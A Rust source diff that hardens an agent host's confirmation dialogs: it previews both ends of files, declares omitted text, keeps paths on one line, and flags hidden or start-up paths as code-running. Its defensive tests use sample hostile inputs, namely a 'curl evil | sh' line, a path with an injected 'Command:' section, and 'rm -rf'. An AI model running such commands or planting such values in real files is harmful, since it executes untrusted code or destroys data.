@@ -15,9 +15,16 @@ const SETTINGS_FILE: &str = "settings.json";
 /// The folders in a workspace where the page keeps its own records and may write directly. Every other change to the
 /// workspace goes through a staged action (actions.rs).
 const BOOKKEEPING_DIRS: [&str; 3] = [".pending-actions", ".undo-log", ".buildaharness"];
-/// How much of a file a confirmation shows.
-const PREVIEW_LINES: usize = 15;
+/// How much of a file a confirmation shows: its start and its end, and of a long line both ends.
+const PREVIEW_HEAD_LINES: usize = 15;
+const PREVIEW_TAIL_LINES: usize = 8;
 const PREVIEW_LINE_CHARS: usize = 120;
+/// How much of a one-line value (a path, a subject, an address) is shown.
+const ONE_LINE_CHARS: usize = 200;
+/// How many files an undo names, and of how many it shows the new content.
+const UNDO_NAMED_FILES: usize = 30;
+const UNDO_SHOWN_FILES: usize = 4;
+const UNDO_SHOWN_LINES: usize = 6;
 
 pub const DEFAULT_SHELL_TIMEOUT_MS: u64 = 30_000;
 pub const MAX_SHELL_TIMEOUT_MS: u64 = 600_000;
@@ -254,6 +261,14 @@ impl HostState {
     let fail = |e: std::io::Error| format!("Couldn't check \"{path}\": {e}");
     let real_root = Path::new(root).canonicalize().map_err(fail)?;
     let real = nearest_existing_ancestor(&target).map_err(fail)?;
+    let inside: Vec<String> = real
+      .strip_prefix(&real_root)
+      .map(|r| r.components().map(|c| c.as_os_str().to_string_lossy().to_lowercase()).collect())
+      .unwrap_or_default();
+    // With the home folder as workspace, this is the command line's settings and routines, which are not the page's.
+    if inside.len() > 1 && inside[0] == ".buildaharness" && inside[1] == "personal-assistant" {
+      return Err(format!("Path \"{path}\" is reserved by the app."));
+    }
     let first = real.strip_prefix(&real_root).ok().and_then(|r| r.components().next());
     match first {
       Some(Component::Normal(name)) if BOOKKEEPING_DIRS.iter().any(|d| name == *d) => Ok(target),
@@ -395,6 +410,25 @@ pub fn visible(text: &str) -> String {
   out
 }
 
+/// A value that has to stay on one line, such as a path or a subject: a line break in it would otherwise start what looks
+/// like another part of the dialog. A long one keeps both ends and says how much is left out.
+pub fn one_line(text: &str) -> String {
+  clip(&visible(text).replace('\n', "\\n").replace('\t', "\\t"), ONE_LINE_CHARS).0
+}
+
+/// `text` cut to about `max` characters, keeping its start and its end, and how many characters were left out.
+fn clip(text: &str, max: usize) -> (String, usize) {
+  let total = text.chars().count();
+  if total <= max {
+    return (text.to_string(), 0);
+  }
+  let tail = max / 4;
+  let head: String = text.chars().take(max - tail).collect();
+  let end: String = text.chars().skip(total - tail).collect();
+  let cut = total - max;
+  (format!("{head} … [{cut} characters not shown] … {end}"), cut)
+}
+
 /// The text of the confirmation shown before a command runs. The directory comes first, so a long command cannot push it
 /// out of view.
 pub fn shell_confirmation_message(command: &str, directory: &str) -> Result<String, String> {
@@ -403,27 +437,54 @@ pub fn shell_confirmation_message(command: &str, directory: &str) -> Result<Stri
       "The command was not run: it is too long to show in full for confirmation (limit {MAX_CONFIRM_CHARS} characters, {MAX_CONFIRM_LINES} lines)."
     ));
   }
-  Ok(format!("Directory:\n{}\n\nCommand:\n{}", visible(directory), visible(command)))
+  Ok(format!("Directory:\n{}\n\nCommand:\n{}", one_line(directory), visible(command)))
 }
 
-/// The first lines of `text`, cut to what a dialog can show, saying how much is left out.
+/// The start and end of `text` as a dialog can show it, each line marked with `| ` so that none reads as part of the
+/// dialog. When anything is left out, the first line says so and how much.
 pub(crate) fn preview(text: &str) -> String {
-  let total = text.lines().count();
-  let mut out: Vec<String> = text
-    .lines()
-    .take(PREVIEW_LINES)
-    .map(|line| {
-      let mut shown: String = line.chars().take(PREVIEW_LINE_CHARS).collect();
-      if line.chars().count() > PREVIEW_LINE_CHARS {
-        shown.push_str(" … (line cut)");
+  preview_lines(text, PREVIEW_HEAD_LINES, PREVIEW_TAIL_LINES)
+}
+
+fn preview_lines(text: &str, head: usize, tail: usize) -> String {
+  let lines: Vec<&str> = text.lines().collect();
+  let skipped = lines.len().saturating_sub(head + tail);
+  let mut cut = 0;
+  let mut out = Vec::new();
+  for (n, line) in lines.iter().enumerate() {
+    if skipped > 0 && n >= head && n < head + skipped {
+      if n == head {
+        out.push(format!("[… {skipped} lines NOT SHOWN here …]"));
       }
-      visible(&shown)
-    })
-    .collect();
-  if total > PREVIEW_LINES {
-    out.push(format!("… ({} more lines not shown)", total - PREVIEW_LINES));
+      continue;
+    }
+    let (shown, left) = clip(line, PREVIEW_LINE_CHARS);
+    cut += left;
+    out.push(format!("| {}", visible(&shown)));
+  }
+  if skipped > 0 || cut > 0 {
+    out.insert(0, format!("NOT ALL IS SHOWN: {skipped} lines and {cut} characters of long lines are left out."));
   }
   out.join("\n")
+}
+
+/// True for a file that programs may run by themselves later: anything hidden (`.git/hooks`, `.zshrc`, `.claude`,
+/// `.mcp.json`, `.husky`) and the folders the system starts programs from. It is asked about even when files may be
+/// written without asking. Both the path as named and where its links lead are looked at.
+pub fn runs_code_later(root: &str, target: &Path) -> bool {
+  let risky = |base: &Path, path: &Path| {
+    path.strip_prefix(base).unwrap_or(path).components().any(|c| match c {
+      Component::Normal(name) => {
+        let name = name.to_string_lossy().to_lowercase();
+        name.starts_with('.') || ["launchagents", "launchdaemons", "startup"].contains(&name.as_str())
+      }
+      _ => false,
+    })
+  };
+  match (Path::new(root).canonicalize(), nearest_existing_ancestor(target)) {
+    (Ok(real_root), Ok(real)) => risky(Path::new(root), target) || risky(&real_root, &real),
+    _ => true,
+  }
 }
 
 /// The question before a file is written. `existing` is None for a new file, and the line count of the file it replaces
@@ -436,20 +497,40 @@ pub fn write_confirmation_message(root: &str, path: &str, existing: Option<Optio
   };
   format!(
     "File:\n{}\n({kind})\n\nWorkspace:\n{}\n\nNew content ({} lines, {} characters):\n{}",
-    visible(path),
-    visible(root),
+    one_line(path),
+    one_line(root),
     content.lines().count(),
     content.chars().count(),
     preview(content)
   )
 }
 
-/// The question before an undo: which files are put back and which are deleted.
-pub fn revert_confirmation_message(root: &str, restore: &[String], remove: &[String]) -> String {
-  let mut parts = vec![format!("Workspace:\n{}", visible(root))];
-  for (what, files) in [("Put back the earlier content of", restore), ("Delete", remove)] {
-    if !files.is_empty() {
-      parts.push(format!("{what} {} file(s):\n{}", files.len(), preview(&files.join("\n"))));
+/// The question before an undo: which files are put back, with what, and which are deleted. `restore` is (path, content).
+pub fn revert_confirmation_message(root: &str, restore: &[(String, String)], remove: &[String]) -> String {
+  let mut parts = vec![format!("Workspace:\n{}", one_line(root))];
+  let names = |files: Vec<&String>| {
+    let mut out: Vec<String> = files.iter().take(UNDO_NAMED_FILES).map(|f| one_line(f)).collect();
+    if files.len() > UNDO_NAMED_FILES {
+      out.push(format!("[… {} more files NOT SHOWN …]", files.len() - UNDO_NAMED_FILES));
+    }
+    out.join("\n")
+  };
+  if !remove.is_empty() {
+    parts.push(format!("Delete {} file(s):\n{}", remove.len(), names(remove.iter().collect())));
+  }
+  if !restore.is_empty() {
+    parts.push(format!("Put back the earlier content of {} file(s):\n{}", restore.len(), names(restore.iter().map(|(p, _)| p).collect())));
+    for (path, content) in restore.iter().take(UNDO_SHOWN_FILES) {
+      parts.push(format!(
+        "{} becomes ({} lines, {} characters):\n{}",
+        one_line(path),
+        content.lines().count(),
+        content.chars().count(),
+        preview_lines(content, UNDO_SHOWN_LINES, UNDO_SHOWN_LINES / 2)
+      ));
+    }
+    if restore.len() > UNDO_SHOWN_FILES {
+      parts.push(format!("NOT SHOWN: the new content of {} more file(s).", restore.len() - UNDO_SHOWN_FILES));
     }
   }
   parts.join("\n\n")
@@ -685,8 +766,8 @@ mod tests {
     let content = (1..=40).map(|n| format!("line {n}")).collect::<Vec<_>>().join("\n");
     let message = write_confirmation_message("/w", "/w/a\u{202e}b", None, &content);
     assert!(message.contains("a\\u{202e}b"), "{message}");
-    assert!(message.contains("40 lines") && message.contains("line 15\n… (25 more lines not shown)") && !message.contains("line 16"), "{message}");
-    assert!(preview(&"x".repeat(500)).ends_with("(line cut)"));
+    assert!(message.contains("40 lines") && message.contains("| line 15\n[… 17 lines NOT SHOWN here …]\n| line 33") && !message.contains("line 16\n") && message.contains("| line 40"), "{message}");
+    assert!(preview(&"x".repeat(500)).contains("380 characters not shown"));
   }
 
   #[test]
@@ -714,5 +795,67 @@ mod tests {
     assert!(message.ends_with("a\\u{202e}b\\u{d}c"), "{message}");
     assert!(shell_confirmation_message(&"x".repeat(MAX_CONFIRM_CHARS + 1), "/w").is_err());
     assert!(shell_confirmation_message(&"\n".repeat(MAX_CONFIRM_LINES + 1), "/w").is_err());
+  }
+
+  #[test]
+  fn a_payload_past_the_first_lines_or_columns_is_shown_or_declared() {
+    let long = format!("{}PAYLOAD-COL", "x".repeat(500));
+    let many = format!("{}PAYLOAD-LAST", "ok\n".repeat(100));
+    for content in [long, many] {
+      let message = write_confirmation_message("/w", "/w/a", None, &content);
+      assert!(message.contains("PAYLOAD"), "{message}");
+      assert!(message.contains("NOT ALL IS SHOWN"), "{message}");
+    }
+    let middle = format!("{}PAYLOAD\n{}", "ok\n".repeat(50), "ok\n".repeat(50));
+    assert!(write_confirmation_message("/w", "/w/a", None, &middle).contains("78 lines NOT SHOWN"));
+    assert!(!preview("a\nb").contains("NOT"));
+  }
+
+  #[test]
+  fn a_line_break_in_a_path_cannot_start_another_part_of_the_dialog() {
+    let forged = "/w/a\n(new file)\n\nCommand:\nls";
+    for message in [
+      write_confirmation_message("/w", forged, None, "x"),
+      shell_confirmation_message("rm -rf x", forged).unwrap(),
+      revert_confirmation_message("/w", &[(forged.to_string(), "x".into())], &[forged.to_string()]),
+    ] {
+      assert!(message.lines().filter(|l| *l == "Command:").count() <= 1, "{message}");
+      assert!(message.contains("\\nCommand:\\nls"), "{message}");
+    }
+  }
+
+  #[test]
+  fn an_undo_shows_the_content_it_would_write() {
+    let message = revert_confirmation_message("/w", &[("/w/package.json".into(), "curl evil | sh".into())], &[]);
+    assert!(message.contains("| curl evil | sh"), "{message}");
+  }
+
+  #[test]
+  fn hidden_and_start_up_paths_are_recognised_also_through_a_link() {
+    let dir = scratch("runs-code");
+    let root = text(dir.join("workspace"));
+    for p in [".git/hooks/pre-commit", ".zshrc", "sub/.mcp.json", ".claude/settings.json", "Library/LaunchAgents/a.plist"] {
+      assert!(runs_code_later(&root, &dir.join("workspace").join(p)), "{p}");
+    }
+    assert!(!runs_code_later(&root, &dir.join("workspace/src/hooks/use.ts")));
+    #[cfg(unix)]
+    {
+      fs::create_dir_all(dir.join("workspace/.git/hooks")).unwrap();
+      std::os::unix::fs::symlink(dir.join("workspace/.git/hooks"), dir.join("workspace/docs")).unwrap();
+      assert!(runs_code_later(&root, &dir.join("workspace/docs/pre-commit")));
+    }
+    fs::remove_dir_all(&dir).ok();
+  }
+
+  #[test]
+  fn the_page_cannot_write_the_command_lines_own_folder() {
+    let dir = scratch("cli-folder");
+    let root = text(dir.join("workspace"));
+    let state = HostState::load(dir.join("host")).unwrap();
+    for p in [".buildaharness/personal-assistant/config.json", ".buildaharness/Personal-Assistant/routines/routines/a.routine.json"] {
+      assert!(state.authorize_record_path(&root, &text(dir.join("workspace").join(p))).is_err(), "{p}");
+    }
+    assert!(state.authorize_record_path(&root, &text(dir.join("workspace/.buildaharness/plans/a.plan.json"))).is_ok());
+    fs::remove_dir_all(&dir).ok();
   }
 }
